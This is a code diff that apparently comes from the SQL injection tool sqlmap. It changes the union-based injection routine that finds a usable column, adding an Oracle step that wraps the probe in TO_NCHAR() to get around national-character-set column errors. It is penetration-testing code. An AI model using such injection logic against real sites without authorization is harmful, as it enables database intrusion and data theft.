@@ -307,13 +307,17 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
     # Unbiased approach for searching appropriate usable column
     random.shuffle(positions)
 
-    steps = [(UNION_MIN_RESPONSE_CHARS << 2, None), (UNION_MIN_RESPONSE_CHARS, None)]
+    steps = [(UNION_MIN_RESPONSE_CHARS << 2, None, None), (UNION_MIN_RESPONSE_CHARS, None, None)]
 
     # Note: generic concatenation (i.e. CONCAT()) is not supported on SQLite < 3.44
     if not Backend.getIdentifiedDbms():
-        steps.append((UNION_MIN_RESPONSE_CHARS, DBMS.SQLITE))
+        steps.append((UNION_MIN_RESPONSE_CHARS, DBMS.SQLITE, None))
 
-    for charCount, dbms in steps:
+    # Note: regular string can't be merged with a national character set column (e.g. NVARCHAR2) on Oracle (i.e. ORA-12704)
+    if Backend.getIdentifiedDbms() == DBMS.ORACLE and kb.unionTemplate is None:
+        steps.append((UNION_MIN_RESPONSE_CHARS, None, "TO_NCHAR(%s)"))
+
+    for charCount, dbms, wrapper in steps:
         if vector:
             break
 
@@ -324,6 +328,9 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
         # the UNION ALL SELECT statement to test it the target URL is
         # affected by an exploitable union SQL injection vulnerability
         for position in positions:
+            if wrapper:
+                kb.unionTemplate = [wrapper if _ == position else kb.uChar for _ in xrange(count)]
+
             # Prepare expression with delimiters
             randQuery = randomStr(charCount)
             phrase = ("%s%s%s" % (kb.chars.start, randQuery, kb.chars.stop)).lower()
@@ -393,6 +400,9 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
 
             if vector:
                 Backend.setDbms(dbms)
+
+        if wrapper and not vector:
+            kb.unionTemplate = None
 
     return validPayload, vector
 
